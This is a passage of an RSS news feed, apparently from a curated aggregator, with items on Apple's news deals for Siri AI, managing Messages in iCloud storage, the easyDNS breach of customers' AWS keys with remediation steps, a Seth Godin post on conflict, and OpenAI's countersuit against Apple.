-<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Apple signs AP and other publishers so Siri AI can answer news questions, a big shift in how Siri works. (score 7)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;MacStories&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Apple has announced partnerships with a long list of publishers whose news coverage will be available in Siri AI. Media companies such as Associated Press, The Atlantic, Australian Broadcasting Corporation, Axios, BBC, The Chosun Daily, CNN, Condé Nast, The Globe and Mail, The Guardian, Hearst, Los Angeles Times, Newsmax, People Inc., Postmedia, RNZ, Sports Illustrated, […]&lt;/p&gt;</description>
-<content:encoded><![CDATA[<p><b>Why:</b> Apple signs AP and other publishers so Siri AI can answer news questions, a big shift in how Siri works. (score 7)<p>From <b>MacStories</b>.</p><hr/>
-    <p><a href="https://www.apple.com/newsroom/2026/11/apple-partnerships-expand-access-to-news-content-in-siri-ai-responses/">Apple has announced</a> partnerships with a long list of publishers whose news coverage will be available in Siri AI. Media companies such as Associated Press, The Atlantic, Australian Broadcasting Corporation, Axios, BBC, The Chosun Daily, CNN, Condé Nast, The Globe and Mail, The Guardian, Hearst, Los Angeles Times, Newsmax, People Inc., Postmedia, RNZ, Sports Illustrated, Telegraph, Toronto Star, The Washington Post, USA TODAY, and local news outlets like The Arizona Republic, The Detroit News, The Indianapolis Star, and The Tennessean will all be available as sources of timely Siri news responses.</p>
-    <p>Many of these publications are already available in Apple News, but their addition to Siri AI will help fill gaps in Siri’s current-events knowledge that were noticeable over the summer <a href="https://www.macstories.net/stories/macos-27-the-macstories-review/5/#world-knowledge">when I was testing macOS Golden Gate</a>. As a small publisher, I’m concerned by these sorts of deals because they’re reserved for the largest publications and may further drain the web of traditional browser traffic, but as a user, I’m glad to see Siri AI continue to evolve and improve.</p>
-  ]]></content:encoded>
-</item>
-<item>
-<title>The unbearable heaviness of Messages in iCloud</title>
-<link>https://sixcolors.com/post/2026/11/the-unbearable-heaviness-of-messages-in-icloud/</link>
-<guid isPermaLink="false">4537fe309a6b69a4</guid>
-<pubDate>Tue, 01 Dec 2026 00:18:05 +0000</pubDate>
-<author>Six Colors</author>
-<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Snell digs into why Messages in iCloud has become a heavy, fragile sync burden. (score 7)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Six Colors&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;The advent of Messages in iCloud solved a persnickety problem several years ago that revolved around the issue of presence and synchronization. Presence can be defined as the device you’re using among your multiple devices.…&lt;/p&gt;</description>
-<content:encoded><![CDATA[<p><b>Why:</b> Snell digs into why Messages in iCloud has become a heavy, fragile sync burden. (score 7)<p>From <b>Six Colors</b>.</p><hr/><figure><img alt="Glenn Fleishman, art by Shafer Brown" height="778" src="https://i0.wp.com/sixcolors.com/wp-content/uploads/2025/06/glenn-shaferbrown.png?ssl=1&#038;w=1380&#038;quality=90" width="1360" /></figure>
-<p>The advent of Messages in iCloud solved a persnickety problem several years ago that revolved around the issue of <em>presence</em> and synchronization. Presence can be defined as the device you&#8217;re using among your multiple devices. It took Apple and Google a while to get their ecosystems to really grasp that. Without presence, you can be notified in many different locations at once about the same thing. (This can obviously still happen.)</p>
-<p>Sync is more easily explained: you want all your stuff everywhere, preferably shortly after something is done somewhere. With Messages, you receive a message on your iPhone and you expect that it will also be on your Mac and iPad, maybe within a few seconds. Before Messages in iCloud, however, if those devices weren&#8217;t powered up or active, it wasn&#8217;t always the case that the messages synced up. Sometimes, they&#8217;d catch up, but not always.</p>
-<p>So you could wind up with different sets of messages everywhere. Messages in iCloud was Apple&#8217;s solution: everything syncs! (Although it added a huge security hole in the end-to-end encryption promise of iMessage that Advanced Data Protection for iCloud fixed.)</p>
-<p>That&#8217;s the end of the column. Problem solved. No, wait, I&#8217;m actually answering a question from Six Colors reader J. Snell. No, that&#8217;s too obvious, let&#8217;s call him Jason S.:</p>
-<blockquote><p>
-  I have an enormous amount of Messages files taking up space on my Macs. I don’t want to lose access to the content that’s “Messages in the Cloud,” but I don’t need to have it resident on my personal Mac, my Mac server, not to mention what might be on my iPhone. What are my storage management options?</p>
-<p>  Hard mode: I have a Mac server that’s logged into Messages. It has Messages in the Cloud turned off, but still apparently has a large number of media files in Messages. If I set the Messages on that Mac to “keep only 30 days,” does that affect my Messages history everywhere, or just on that one Mac? Is it safe for me to delete things there to save space without deleting access for the rest of my account?! HELP ME GLENN!
-</p></blockquote>
-<p>Whoa, whoa, J.S., let&#8217;s dial that down a notch, and then get into it.</p>
-
-<h2>Cache as cache can</h2>
-<p>Apple didn&#8217;t engineer Messages in iCloud well at all.<sup id="fnref-42552-icloud"><a class="jetpack-footnote" href="https://sixcolors.com/post/2026/11/the-unbearable-heaviness-of-messages-in-icloud/#fn-42552-icloud" title="Read footnote.">1</a></sup> You&#8217;d think the company might have improved it over time, but apparently it finished the feature, dusted off its hands, and walked away, not listening to plaintive cries from users.</p>
-<figure><img alt="Two iPhone settings screenshots: Messages storage showing 4.8 GB of Documents &amp; Data with a recommendation to review large attachments, and Messages in iCloud settings showing 46.2 GB used and 3,261,301 messages stored." height="1261" src="https://i0.wp.com/sixcolors.com/wp-content/uploads/2026/11/messages-i-messages-i-1380-6c.png?ssl=1&#038;w=1380&#038;quality=90" width="1380" /><p><em>Two iPhone settings screenshots: Messages storage showing 4.8 GB of Documents &amp; Data with a recommendation to review large attachments, and Messages in iCloud settings showing 46.2 GB used and 3,261,301 messages stored.</em></p><figcaption>At left, iOS’s storage management for Messages. At right, the iCloud settings for Messages in iCloud (or iCloud Messages).</figcaption></figure>
-<p>More or less, you have two dials to twiddle:</p>
-<figure class="pull-right"><img alt="macOS storage management window for Messages, totaling 5.91 GB, listing large attachments sorted by size, mostly HEIC images and videos around 100–117 MB each, with Show in Finder, Delete, and Done buttons." height="952" src="https://i0.wp.com/sixcolors.com/wp-content/uploads/2026/11/messages-mac-attachments-bordered-6c.png?ssl=1&#038;w=1380&#038;quality=90" width="1304" /><p><em>macOS storage management window for Messages, totaling 5.91 GB, listing large attachments sorted by size, mostly HEIC images and videos around 100–117 MB each, with Show in Finder, Delete, and Done buttons.</em></p><figcaption>Attachments on a Mac are barely previewed and undifferentiated.</figcaption></figure>
-<ul>
-<li><strong>Download Attachments:</strong> You can set this to 30 Days or click or tap Download All in Settings/System Settings: <em>Your Account</em>: iCloud: Messages. You can&#8217;t change the duration or purge all downloaded attachments. The only option is to do the opposite of what you might want, which is to tap or click Download All.</li>
-<li><strong>Manage attachments on an iPhone or iPad:</strong> Via Settings: General: iPhone/iPad Storage, tap Review Large Attachments if that option appears, or tap Messages, then tap anything under Documents, which includes Photos, Videos, and Other, a category that includes audio and other forms of attachment.</li>
-<li><strong>Manage attachments on a Mac:</strong> Go to System Settings: General: Storage, and click the info icon to the right of Messages after your Mac finishes calculating sizes (if needed). This shows an undifferentiated mass of attachments.</li>
-</ul>
-<figure class="pull-right"><img alt="iPhone settings screen titled &quot;Download Attachments&quot; with a blue &quot;Download All Attachments&quot; button. Text below explains that attachments are removed automatically when the iPhone is low on space and can be redownloaded from iCloud anytime." height="678" src="https://i0.wp.com/sixcolors.com/wp-content/uploads/2026/11/messages-ios27-change-attachments-bordered-6c.png?ssl=1&#038;w=1380&#038;quality=90" width="1210" /><p><em>iPhone settings screen titled &quot;Download Attachments&quot; with a blue &quot;Download All Attachments&quot; button. Text below explains that attachments are removed automatically when the iPhone is low on space and can be redownloaded from iCloud anytime.</em></p><figcaption>Read the text here carefully: it applies only to an iPhone or iPad.</figcaption></figure>
-<p>Download Attachments is described by Apple on an iPhone or iPad with this text: &#8220;If your iPhone/iPad is low on space, attachments including photos and videos are automatically removed. They can be downloaded again from iCloud at any time.&#8221; The Mac&#8217;s dialog lacks this verbiage, but I assume it&#8217;s the same behavior, and Apple doesn&#8217;t document what it&#8217;s doing here at all.</p>
-<p>The trouble is: what does &#8220;low on space&#8221; mean? For many of us, our iPhone or iPad is constantly low on space, with the operating system mediating the optimization and iCloud settings to evict unnecessary locally cached data. We have to go deepish within Settings to even know what storage space remains available.</p>
-<p>On a Mac, however, the situation both is and <em>feels</em> different. (And I say this as the author of &#8220;is my drive nearly full?&#8221; software <a href="https://apps.apple.com/us/app/mister-plimsoll/id6770145335?mt=12">Mister Plimsoll</a>.) Those of us working with media or design files—like those used with Photoshop, InDesign, Affinity, Logic Pro, or Final Cut Pro—may be watching the dial go from yellow edging into red as we work. Time Machine, Backblaze, and other caches can suddenly balloon if we can&#8217;t reach the Internet or a backup drive.</p>
-<p>Our Mac&#8217;s startup volume is like some kind of giant gas bag that is filled and expels components, sometimes swelling, sometimes sagging. It is my expectation that, despite the 30 Days label, the Messages attachments cache evicts files only when things get tight. As I examine my attachments on a Mac, I find ones that are months old, mixed in with more recent ones.</p>
-<p>So what to do? Nothing. That&#8217;s right! Nothing!</p>
-<h2>Delete after reading</h2>
-<p>At first glance, you&#8217;d think, &#8220;Hey, I can manually delete attachments, including en masse, <em>and</em> these deletions only remove the locally cached copies of these files. The permanent archive remains in iCloud, occupying space, and attachments can be resurrected when you view old messages in conversations on any of your devices, regardless of the local cache status.&#8221;</p>
-<p>Sadly, no. When you use the pathway described earlier, click the info icon, and see all the attachments stored locally, deleting these attachments removes them <em>everywhere and forever</em>, unlike on an iPhone or iPad&#8217;s different path.</p>
-<figure class="pull-right"><img alt="A macOS Messages dialog with the green Messages icon asks, &quot;Are you sure you want to delete the 59 selected items?&quot; noting it will free 3.22 GB of storage and can't be undone, with Cancel and red Delete buttons." height="502" src="https://i0.wp.com/sixcolors.com/wp-content/uploads/2026/11/messages-cant-undo-27-bordered-6c.png?ssl=1&#038;w=1380&#038;quality=90" width="522" /><p><em>A macOS Messages dialog with the green Messages icon asks, &quot;Are you sure you want to delete the 59 selected items?&quot; noting it will free 3.22 GB of storage and can't be undone, with Cancel and red Delete buttons.</em></p><figcaption>This message is true!</figcaption></figure>
-<p>When you select one or more items, then click Delete, you get an ominous message: &#8220;You can&#8217;t undo this action.&#8221; If you have iCloud Messages enabled, this deletes the attachment everywhere. Boo, Apple, boo.</p>
-<p>Now, for Jason S.&#8217;s HARD MODE question above: If you don&#8217;t have iCloud Messages enabled on that Mac, deleting attachments doesn&#8217;t sync back to your stored messages. It only deletes attachments on that Mac.</p>
-<p><strong>WARNING!</strong> As with all things that Apple fails to document properly, I would both believe what I say and test it in your configuration by finding an attachment you wouldn&#8217;t miss (or use Show in Finder to make a local copy outside of the cache), delete it, and see if you can still view it on your devices that <em>are</em> using iCloud Messages.</p>
-<h2>30 days to leave your server</h2>
-<p>For our reader&#8217;s other HARD MODE question: Jason S., you shouldn&#8217;t be able to choose a Keep Messages setting when iCloud Messages is disabled on a Mac!<sup id="fnref-42552-snell"><a class="jetpack-footnote" href="https://sixcolors.com/post/2026/11/the-unbearable-heaviness-of-messages-in-icloud/#fn-42552-snell" title="Read footnote.">2</a></sup></p>
-<p>Apple only enables that setting—as far as I can tell in testing and documentation—if iCloud Messages is turned on, in which case it does affect all messages everywhere.</p>
-<h2>No Gas-X for Mac attachments</h2>
-<p>While I&#8217;d like to tell you how to relieve Messages bloating on a Mac, I&#8217;m afraid that too-full feeling may persist until Apple improves the underlying issue.</p>
-<p>In other words, don&#8217;t hold your breath—you&#8217;re already feeling the pressure!</p>
-<p>[<em>Got a question for the column? You can email glenn@sixcolors.com or use</em> <code>/glenn</code> <em>in our <a href="https://sixcolors.com/subscribe/">subscriber-only</a> Discord community.</em>]</p>
-<div class="footnotes">
-<hr />
-<ol>
-<li id="fn-42552-icloud">
-In fact, people aren&#8217;t even sure what to call it. Reader Jason says &#8220;Messages in the Cloud,&#8221; but Apple currently calls it both &#8220;Messages in iCloud&#8221; and &#8220;iCloud Messages.&#8221;&#160;<a href="https://sixcolors.com/post/2026/11/the-unbearable-heaviness-of-messages-in-icloud/#fnref-42552-icloud" title="Return to main content.">&#8617;</a>
-</li>
-<li id="fn-42552-snell">
-What sick game are you playing here, Snell? Or should I call you…Jigsaw?&#160;<a href="https://sixcolors.com/post/2026/11/the-unbearable-heaviness-of-messages-in-icloud/#fnref-42552-snell" title="Return to main content.">&#8617;</a>
-</li>
-</ol>
-</div>]]></content:encoded>
-</item>
-<item>
-<title>easyDNS Breach Exposes Customer AWS Keys and Mail Password Hashes, with Key Misuse Reported</title>
-<link>https://thehackernews.com/2026/11/easydns-breach-exposes-customer-aws.html</link>
-<guid isPermaLink="false">409e2b0100b0ec05</guid>
-<pubDate>Tue, 01 Dec 2026 00:18:05 +0000</pubDate>
-<author>The Hacker News</author>
-<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; easyDNS breach leaked customer AWS keys with misuse reported, a sharp key management lesson. (score 7)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;The Hacker News&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;A breach at easyDNS has exposed the AWS keys customers stored with the Canadian domain registrar and DNS provider, along with customer contact data and password hashes from its easyMail service. The company said it found an unauthorized login to its own AWS account last Wednesday morning, the same morning customers reported unauthorized use of their stored keys. Anyone who keeps an AWS key in&lt;/p&gt;</description>
-<content:encoded><![CDATA[<p><b>Why:</b> easyDNS breach leaked customer AWS keys with misuse reported, a sharp key management lesson. (score 7)<p>From <b>The Hacker News</b>.</p><hr/>
-    <img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEgg4VFZs-B9AodfkZcWrIXqMNzrAymUhBpV3_ISWPWd0DF987B-zgYMRnQntmomihCcD4qSHByTi0hLNNeD8dlgodjol7ouXK-HWFIZET3JlspWuD5bY-n6toeptVq19M31V-ZtBeEI47On913GJOjLHvEpmzxcqHCnWfTUFvaq1fM651ezkqp0O6V-ppI/s1600/easydns.jpg"/>
-    <p>A breach at easyDNS has exposed the AWS keys customers stored with the Canadian domain registrar and DNS provider, along with customer contact data and password hashes from its easyMail service.</p>
-    <p>The company said it found an unauthorized login to its own AWS account last Wednesday morning, the same morning customers reported unauthorized use of their stored keys.</p>
-    <p>Anyone who keeps an AWS key in the registrar's control panel should rotate it now, and easyMail users should change their passwords. The company disclosed the breach last Thursday and posted a progress update today.</p>
-    <p>The exposed data varies by customer. It may include names, email and postal addresses, phone and fax numbers, and limited billing data. For customers on recurring billing, the billing data covers the last four card digits, the expiry date, the postal code, and the billing name, address, and phone number.</p>
-    <p>The first alarm was narrower than that. During its investigation, the company found "the breach went beyond the AWS keys," its <a href="https://easydns.com/blog/2026/11/27/easydns-data-breach/">breach notice</a> says.</p>
-    <p>"NO credit card numbers were obtained," the notice says, and control-panel passwords, REST API keys, dynamic DNS tokens, and account recovery codes and security questions were not taken either. Control-panel passwords are still being reset at next login as a precaution.</p>
-    <h3>What to Do Now</h3>
-    <p>An <a href="https://easydns.com/blog/2026/11/26/urgent-rotate-aws-keys-stored-in-easydns-cp-immediately/">urgent alert</a> the registrar posted last Wednesday, a day before the full disclosure, carried the instruction in capitals. "PLEASE ROTATE YOUR AWS KEYS IMMEDIATELY," it said.</p>
-    <p>For affected customers, four steps follow from the company's notices and AWS's own guidance:</p>
-    <ul>
-      <li>Rotate any AWS key stored in the control panel: create a new key, update the applications that use it, then deactivate and delete the old one.</li>
-      <li>Check the AWS account the key belongs to for activity you did not authorize. AWS's <a href="https://repost.aws/knowledge-center/potential-account-compromise">incident response steps</a> cover reviewing CloudTrail history and IAM for new keys, roles, or policies you did not create, checking resources in every region, and reviewing billing.</li>
-      <li>Change your easyMail password, and change it on any other service where you reused it.</li>
-      <li>Complete the forced control-panel password reset at your next login.</li>
-    </ul>
-    <p>The stored keys exist because of easyRoute53, which keeps DNS records in sync between the registrar and Amazon Route 53. In its custom setup, described in the <a href="https://kb.easydns.com/knowledge/easyroute53/">integration documentation</a>, the customer pastes an AWS access key ID and secret access key into the control panel so the service can push DNS changes into their AWS account.</p>
-    <p>A stolen key is a working credential for the customer's own AWS account until the customer revokes or rotates it. How far it reaches depends on the permissions attached to it: one scoped to Route 53 reaches DNS records, and a broader one reaches whatever else it was allowed to touch.</p>
-    <p>What was done with any misused key is the open question. The notices record customer reports of unauthorized use, and the company said last Wednesday it suspected more than one compromised key, but neither notice describes specific activity inside any customer's AWS account.</p>
-    <p>easyDNS stored easyMail password hashes as unsalted SHA-256, and its notice warned that weaker passwords may be crackable as a result.</p>
-    <p>SHA-256 is built for speed, which is the problem here. OWASP's <a href="https://cheatsheetseries.owasp.org/cheatsheets/Password_Storage_Cheat_Sheet.html">password storage guidance</a> rules out fast hash algorithms for passwords: an attacker with a copy of the hashes can test a huge number of guesses offline. Without unique salts, precomputed guesses also work across users.</p>
-    <p>Since yesterday, easyMail passwords have been hashed with SHA-512-CRYPT using unique salts and 50,000 rounds, today's update says.</p>
-    <p>The new scheme protects passwords from here on. It does nothing for the copies already exposed, so the password change still stands.</p>
-    <p>The Route 53 integration has been off since last Wednesday. It was first expected back by the end of the weekend, and today's update moves the target to later in the day. The same update takes cryptocurrency payments offline until further notice.</p>
-    <p>In April, an attacker fooled the company into running a bogus account recovery and briefly hijacked eth.limo, a gateway for Ethereum Name Service domains, as described in its <a href="https://easydns.com/blog/2026/04/18/we-screwed-up-and-we-own-it-the-eth-limo-shtshow-is-on-us/">April disclosure</a>.</p>
-    <p>"No other customers were impacted, no easyDNS systems or data have been compromised, this incident was confined to human processes on a single account," the company said at the time.</p>
-    <p>The custom integration rests on standing keys handed to an outside company, which is the pattern AWS warns about. Its <a href="https://docs.aws.amazon.com/wellarchitected/latest/framework/sec03-bp05.html">third-party access guidance</a> tells account holders to grant outside services access via IAM roles and temporary credentials rather than long-term access keys, because temporary credentials remove the standing secret that an exposed key leaves behind.</p>
-    <p><a href="https://news.google.com/publications/CAAqLQgKIidDQklTRndnTWFoTUtFWFJvWldoaFkydGxjbTVsZDNNdVkyOXRLQUFQAQ">Google News</a>,</p>
-  ]]></content:encoded>
-</item>
-<item>
-<title>Conflict might be their goal</title>
-<link>https://seths.blog/2026/11/conflict-might-be-their-goal/</link>
-<guid isPermaLink="false">3ab146af231376ea</guid>
-<pubDate>Tue, 01 Dec 2026 00:18:05 +0000</pubDate>
-<author>Seth&#x27;s Blog</author>
-<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; Seth Godin on recognizing when the other side actually wants conflict, useful for any leader. (score 7)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Seth&amp;#x27;s Blog&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Most of us seek out peace, satisfaction, mutual connection or perhaps a bargain. Sometimes, though, people go searching for an argument. Perhaps it helps them fill a hole that was there long before you arrived. It might be a way to deal with fear. Sometimes, people get hooked on the feeling (of danger, of power […]&lt;/p&gt;</description>
-<content:encoded><![CDATA[<p><b>Why:</b> Seth Godin on recognizing when the other side actually wants conflict, useful for any leader. (score 7)<p>From <b>Seth&#x27;s Blog</b>.</p><hr/><p class="wp-block-paragraph">Most of us seek out peace, satisfaction, mutual connection or perhaps a bargain.</p>
-
-
-
-<p class="wp-block-paragraph">Sometimes, though, people go searching for an argument. Perhaps it helps them fill a hole that was there long before you arrived. It might be a way to deal with fear. Sometimes, people get hooked on the feeling (of danger, of power within reach, of the focus their anger brings).</p>
-
-
-
-<p class="wp-block-paragraph">&#8220;The customer is always right&#8221; doesn&#8217;t mean you have to accept everything a customer says and does. It simply means that someone acting in a way that undermines your mission might not deserve to be your customer any longer.</p>
-
-
-
-<p class="wp-block-paragraph">That&#8217;s okay. In fact, it&#8217;s often required.</p>
-
-
-
-<p class="wp-block-paragraph">&#8220;No,&#8221; is a complete sentence, and so is, &#8220;thanks for letting me know.&#8221;</p>
-
-
-
-<p class="wp-block-paragraph">You might not give them the conflict they were looking for, but you&#8217;re not obligated to pay that price.</p>]]></content:encoded>
-</item>
-<item>
-<title>OpenAI Countersues Apple</title>
-<link>https://mjtsai.com/blog/2026/11/30/openai-countersues-apple/</link>
-<guid isPermaLink="false">a83c9e68449a8b34</guid>
-<pubDate>Tue, 01 Dec 2026 00:18:05 +0000</pubDate>
-<author>Michael Tsai</author>
-<description>&lt;p&gt;&lt;b&gt;Why:&lt;/b&gt; OpenAI countersues Apple over hardware trade secrets, escalating a major AI legal fight. (score 7)&lt;/p&gt;&lt;p&gt;From &lt;b&gt;Michael Tsai&lt;/b&gt;.&lt;/p&gt;&lt;p&gt;Anthony Ha (PDF, MacRumors, Slashdot): After Apple sued OpenAI this summer over allegations that the AI company had stolen trade secrets, OpenAI has fired back with a countersuit of its own. According to Bloomberg, the new suit claims that as OpenAI prepared to enter the hardware market, Apple responded “by unlawfully pressuring vendors not to […]&lt;/p&gt;</description>
-<content:encoded><![CDATA[<p><b>Why:</b> OpenAI countersues Apple over hardware trade secrets, escalating a major AI legal fight. (score 7)<p>From <b>Michael Tsai</b>.</p><hr/><p><a href="https://techcrunch.com/2026/11/28/openais-new-countersuit-accuses-apple-of-unlawfully-pressuring-vendors/">Anthony Ha</a> (<a href="https://storage.courtlistener.com/recap/gov.uscourts.cand.474095/gov.uscourts.cand.474095.217.0_1.pdf">PDF</a>, <a href="https://www.macrumors.com/2026/11/30/openai-apple-counterclaim/">MacRumors</a>, <a href="https://yro.slashdot.org/story/26/11/30/1756231/openai-says-apple-is-trying-to-crush-its-hardware-ambitions">Slashdot</a>):</p>
-<blockquote cite="https://techcrunch.com/2026/11/28/openais-new-countersuit-accuses-apple-of-unlawfully-pressuring-vendors/">
-<p>After <a href="https://techcrunch.com/2026/07/10/apple-sues-openai-over-alleged-trade-secret-theft/">Apple sued OpenAI</a> this summer over allegations that the AI company had stolen trade secrets, OpenAI has fired back with a countersuit of its own.</p>
-<p><a href="https://www.bloomberg.com/news/articles/2026-11-27/openai-says-apple-pressured-suppliers-to-shun-its-devices">According to Bloomberg</a>, the new suit claims that as <a href="https://techcrunch.com/2026/07/14/openais-first-hardware-device-is-reportedly-a-screenless-speaker-that-can-move/">OpenAI prepared to enter the hardware market</a>, Apple responded &ldquo;by unlawfully pressuring vendors not to work with OpenAI and using expansive employment restraints to limit OpenAI&rsquo;s access to talented engineers.&rdquo;</p>
-</blockquote>
-
-<p><a href="https://9to5mac.com/2026/11/27/openai-countersues-apple-alleging-trade-secret-theft-and-supplier-threats/">Zac Hall</a>:</p>
-<blockquote cite="https://9to5mac.com/2026/11/27/openai-countersues-apple-alleging-trade-secret-theft-and-supplier-threats/">
-<p>The new action also follows <a href="https://9to5mac.com/2026/10/14/openai-alleges-ex-employee-took-highly-confidential-device-files-to-apple/">OpenAI&rsquo;s October claim</a> that an employee who returned to Apple sent more than 100 confidential files about unreleased OpenAI hardware to personal accounts. Those files allegedly included device images, engineering data, and supplier information.</p>
-<p><a href="https://9to5mac.com/2026/10/15/heres-apples-official-response-to-openais-trade-secret-theft-allegations/">Apple responded at the time</a> that its investigation had not located OpenAI confidential information. The company said it requested more specific information to continue searching and would work with OpenAI to investigate the allegations.</p>
-</blockquote>
-
-<p><a href="https://arstechnica.com/tech-policy/2026/11/openai-says-apple-is-trying-to-crush-its-hardware-ambitions/">Tim Bradshaw</a>:</p>
-<blockquote cite="https://arstechnica.com/tech-policy/2026/11/openai-says-apple-is-trying-to-crush-its-hardware-ambitions/">
-<p>Apple said: &ldquo;OpenAI&rsquo;s counterclaims are a transparent attempt to distract from the substance of Apple&rsquo;s lawsuit, in which OpenAI has already been ordered to stop using Apple&rsquo;s confidential information.&rdquo;</p>
-</blockquote>
-
-<p>Previously:</p>
-<ul>
-<li><a href="https://mjtsai.com/blog/2026/09/02/apples-new-evidence-in-openai-lawsuit/">Apple&rsquo;s New Evidence in OpenAI Lawsuit</a></li>
-<li><a href="https://mjtsai.com/blog/2026/08/04/openai-open-letter-responds-to-apple-lawsuit/">OpenAI Open Letter Responds to Apple Lawsuit</a></li>
-<li><a href="https://mjtsai.com/blog/2026/07/13/apple-sues-openai-over-trade-secrets/">Apple Sues OpenAI Over Trade Secrets</a></li>
-</ul>]]></content:encoded>
 </item>
 </channel></rss>
